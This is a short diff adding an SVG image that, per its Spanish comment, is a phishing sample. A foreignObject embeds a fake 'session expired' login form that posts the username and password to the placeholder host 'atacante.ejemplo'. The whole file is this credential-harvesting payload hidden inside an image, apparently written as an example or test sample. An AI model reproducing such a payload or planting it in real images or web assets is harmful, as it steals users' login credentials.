@@ -1,0 +1,12 @@
+<!-- Phishing: un formulario de inicio de sesión falso dentro del SVG que manda la contraseña a otro sitio -->
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<foreignObject x="0" y="0" width="40" height="20">
+    <div xmlns="http://www.w3.org/1999/xhtml">
+        <p>Tu sesión ha caducado</p>
+        <form action="https://atacante.ejemplo/login" method="post">
+            <input name="usuario"/><input name="contraseña" type="password"/><button>Entrar</button>
+        </form>
+    </div>
+</foreignObject>
+</svg>
